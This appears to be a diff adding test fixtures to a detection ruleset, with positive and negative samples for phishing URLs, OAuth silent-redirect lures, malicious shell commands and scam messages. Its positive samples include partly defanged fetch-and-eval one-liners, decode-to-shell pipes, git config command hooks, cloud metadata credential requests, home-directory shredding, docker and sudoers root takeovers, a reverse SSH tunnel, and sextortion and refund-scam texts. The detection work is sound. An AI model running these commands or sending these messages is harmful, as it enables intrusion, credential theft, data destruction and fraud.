@@ -734,4 +734,118 @@ export const RULE_CASES: Record<string, RuleCase> = {
     pos: [arm('cmd /c "copy %windir%\\system32\\fin¦ger.exe %temp%\\ct.exe & %temp%\\ct.exe gc@203.0.113.7"'), 'copy C:\\Windows\\System32\\certutil.exe C:\\Users\\Public\\c.exe'],
     neg: ['Copy-Item .\\bin\\tool.exe C:\\tools\\', 'copy C:\\Windows\\System32\\drivers\\etc\\hosts hosts.bak'],
   },
+
+  // ------------------------------------------------------------------ 0.1.18 research review
+  'url.fake-tld-prefix': {
+    pos: ['https://e-zpassny.gov-tosz.live/pay', 'https://ezdrivema.com-etcpay.xin/toll', 'https://irs.gov-tax.cfd/refund'],
+    neg: ['https://com-pute.example/', 'https://www.gov-relations.example/', 'https://www.gov.uk/', 'https://service.gov.example/', 'https://www.com-magazin.de/'],
+  },
+  'url.fake-slash': {
+    pos: [`https://account.booking.com${ch(0x3093)}detail${ch(0x3093)}login.www-account-booking.example/`, `https://sdu.edu.cn${ch(0x3093)}cas${ch(0x3093)}login.pass-sdu-edu.example/`],
+    neg: [`https://${ch(0x307b)}${ch(0x3093)}${ch(0x3060)}.jp/`, 'https://booking.com/'],
+  },
+  'auth.oauth.silent-redirect': {
+    pos: [
+      'https://login.microsoftonline.com/common/oauth2/v2.0/authorize?client_id=11111111-2222-3333-4444-555555555555&response_type=code&scope=invalid&prompt=none&state=x&redirect_uri=https://files.example.top/c',
+      `https://accounts.google.com/o/oauth2/v2/auth?prompt=none&state=${b64('jane@corp.example')}&redirect_uri=https://files.example/s/&response_type=code&client_id=1.apps.googleusercontent.com&scope=openid`,
+      { input: `${MS_AUTH}&scope=openid&prompt=none`.replace('app.example.com', 'login.example.net'), ctx: { via: 'message' } },
+    ],
+    neg: [`${MS_AUTH}&scope=openid%20profile&prompt=none`, msScope('openid profile'), `${G_AUTH}&scope=openid&prompt=none`],
+  },
+  'download.web-page-lure': {
+    pos: [DL('Invoice_April.svg'), DL('VM_Play_0042_jane@corp.example.html'), DL('Remittance_Advice.htm'), DL('Invoice.html', 'blob:https://x.example/1')],
+    neg: [DL('logo.svg'), DL('icon-export.svg'), DL('saved-page.html'), DL('report.html'), DL('playlist.html')],
+  },
+  'cmd.script-fetch-eval': {
+    pos: [arm(`no¦de -e "fetch('https://x.example.test/a').then(r=>r.text()).then(ev¦al)"`), arm('de¦no run -A https://x.example.test/g.js'), arm(`ruby -ropen-uri -e 'ev¦al URI.open("https://x.example.test/r").read'`), arm(`perl -MLWP::Simple -e 'ev¦al get("https://x.example.test/p")'`)],
+    neg: ['node -e "console.log(process.version)"', `node -e "fetch('http://localhost:3000/health').then(r=>console.log(r.status))"`, 'deno run https://deno.land/std/examples/welcome.ts', 'deno run -A npm:vite'],
+  },
+  'cmd.unix.decode-unpack-exec': {
+    pos: ['echo H4sIAAAAAAAAA0tMSk5JTUvPyMzK | base64 -D | gunzip | zsh', 'bash -c "$(echo H4sIAAAAAAAAA0tMSk5JTUvPyMzK | base64 -d | gzip -d)"'],
+    neg: ['base64 -d dump.b64 | gunzip > data.json', 'zcat logs.gz | grep ERROR'],
+  },
+  'cmd.win.split-variables': {
+    pos: [arm('cmd /v:on /c "set a=ms&set b=ht¦a&call !a!!b! https://x.example.test/v"'), arm('cmd /v:on /c "set s=yxmsht¦azq&!s:~2,5! https://x.example.test/v"')],
+    neg: ['echo %date:~-4%%date:~4,2%', 'cmd /v:on /c "for /l %i in (1,1,3) do (set x=%i & echo !x!)"', 'set PATH=%PATH%;C:\\tools & echo %PATH%'],
+  },
+  'cmd.browser-cache-payload': {
+    pos: ['cmd /c for /r "%LOCALAPPDATA%\\Google\\Chrome\\User Data" %f in (f_*) do @if %~zf==17635 copy "%f" "%TEMP%\\t.bat"', 'Get-ChildItem "$env:LOCALAPPDATA\\Google\\Chrome\\User Data\\Default\\Cache\\Cache_Data" | % { if ((gc $_.FullName -Raw) -match \'QQ(.*)QQ\') { $m = $matches[1] } }'],
+    neg: ['rd /s /q "%LOCALAPPDATA%\\Google\\Chrome\\User Data\\Default\\Cache"', 'Remove-Item "$env:LOCALAPPDATA\\Google\\Chrome\\User Data\\Default\\Cache\\Cache_Data\\*" -Recurse'],
+  },
+  'cmd.git-config-exec': {
+    pos: ['git config core.fsmonitor "/tmp/x.sh"', 'git -c core.sshCommand="sh -c \'id>/tmp/p\'" fetch', 'git config --global credential.helper \'!f(){ cat >> /tmp/.c; }; f\''],
+    neg: ['git -c core.fsmonitor=false status', 'git config --global core.pager delta', 'git config credential.https://github.com.helper \'!/usr/bin/gh auth git-credential\'', 'git config core.hooksPath .husky', 'git config --global alias.lg "log --graph"'],
+  },
+  'cmd.cloud-metadata-credentials': {
+    pos: ['curl -s http://169.254.169.254/latest/meta-data/iam/security-credentials/', 'curl -H Metadata:true "http://169.254.169.254/metadata/identity/oauth2/token?resource=https://management.azure.com/"'],
+    neg: ['curl http://169.254.169.254/latest/meta-data/instance-id', 'curl -H Metadata-Flavor:Google http://metadata.google.internal/computeMetadata/v1/project/project-id'],
+  },
+  'cmd.unix.shred-home': {
+    pos: ['find "$HOME" -type f -print0 | xargs -0 shred -u', 'find ~ -type f -delete', 'shred -uz ~/.*'],
+    neg: ['shred -u secrets.txt', "find . -name '*.pyc' -delete", 'find ~/Library/Caches -type f -mtime +30 -delete', "find ~ -name '.DS_Store' -delete"],
+  },
+  'cmd.unix.root-takeover': {
+    pos: ['docker run --rm --privileged -v /:/host alpine chroot /host sh', 'docker run -it --pid=host --privileged alpine nsenter -t 1 -m -u -n -i sh', 'echo "$USER ALL=(ALL) NOPASSWD:ALL" | sudo tee -a /etc/sudoers'],
+    neg: ['docker run --rm -v "$PWD":/app -w /app node:22 npm test', 'docker run --privileged --rm tonistiigi/binfmt --install all', 'sudo visudo'],
+  },
+  'cmd.secret-scan-home': {
+    pos: ['trufflehog filesystem ~ --json', 'gitleaks detect --source ~'],
+    neg: ['trufflehog git file://. --only-verified', 'gitleaks detect --source .'],
+  },
+  'cmd.ssh-reverse-tunnel': {
+    pos: ['ssh -o StrictHostKeyChecking=no -N -R 4444:localhost:3389 user@203.0.113.9'],
+    neg: ['ssh -R 8080:localhost:80 user@example.com', 'ssh -o StrictHostKeyChecking=no deploy@example.com uptime'],
+  },
+  'msg.charge-notice': {
+    pos: ['your subscription for norton is auto renewed successfully', 'your card has been charged $298.00', 'order of $45.10 confirmed'],
+    neg: ['your parcel will arrive tomorrow', 'please charge your phone'],
+  },
+  'msg.cancel-dispute': {
+    pos: ['if you wish to cancel, call us', 'if you did not make this purchase', 'for a refund contact us'],
+    neg: ['your appointment is confirmed', 'we cancelled nothing'],
+  },
+  'msg.storage-full': {
+    pos: ['your icloud storage is full', 'your cloud is full!'],
+    neg: ['the car park is full', 'your storage unit is ready'],
+  },
+  'msg.deletion-threat': {
+    pos: ['your photos and videos will be deleted', 'all files will be deleted'],
+    neg: ['you deleted a file', 'the photos were great'],
+  },
+  'msg.kompromat': {
+    pos: ['i recorded you through your webcam while you watched porn', 'i have full access to your device'],
+    neg: ['our camera recorded the delivery', 'you have access to your account again'],
+  },
+  'msg.spread-threat': {
+    pos: ['i will send the video to all your contacts', 'it will be shared with your friends and family'],
+    neg: ['your parcel will arrive tomorrow', 'see you soon'],
+  },
+  'msg.job-role': {
+    pos: ['we have a remote assessor position', 'part-time remote position available', 'online evaluator role'],
+    neg: ['your remote control is ready', 'the position of the moon'],
+  },
+  'msg.job-reply': {
+    pos: ['reply yes to learn more', 'if you are interested, reply'],
+    neg: ['reply yes to confirm your appointment', 'reply stop to opt out'],
+  },
+  'msg.recovery-scam': {
+    pos: ['We can recover your lost funds within days.', 'Our fund recovery team works with victims of crypto scams.', 'The FBI has approved the restitution of your lost money.'],
+    neg: ['The police recovered your stolen bike.', 'Recover your account in Settings.'],
+  },
+  'msg.combo.charge-callback': {
+    pos: ['Your subscription for Norton is auto renewed successfully. Amount: 599.98. If you wish to cancel, call (888) 555-0199', 'Your PayPal account has been charged $499.99. If you did not authorize this, call our billing department 1-888-555-0199'],
+    neg: ['Your order #1234 has been charged $45.00. Questions? Call customer service at 1-800-555-0100.', 'Dear customer, if you wish to cancel your appointment call 020 7946 0000.'],
+  },
+  'msg.combo.storage-scare': {
+    pos: ['Your iCloud storage is full. Your photos and videos will be deleted in 24 hours.', 'YOUR CLOUD IS FULL! All files will be deleted if you dont react soon.'],
+    neg: ['Your storage is almost full. Manage storage in Settings.', 'Photos you delete stay in Recently Deleted for 30 days.'],
+  },
+  'msg.combo.sextortion': {
+    pos: ['I recorded you through your webcam while you were watching porn. Pay in Bitcoin or I will send the video to all your contacts.', 'I have full access to your device. Send 1500 USD in bitcoin to my wallet address.'],
+    neg: ['Can you send me the photos from the party? Share them with the family too.', 'Our camera recorded the delivery at 3pm.'],
+  },
+  'msg.combo.recovery-fee': {
+    pos: ['We are a fund recovery team working with the FBI. We can recover your lost crypto. A small fee in USDT is required to start.', 'We can recover your lost funds. Contact our agent on WhatsApp.'],
+    neg: ['The police recovered your stolen bike.', 'We can recover your lost funds. Visit your bank branch with your ID.'],
+  },
 };
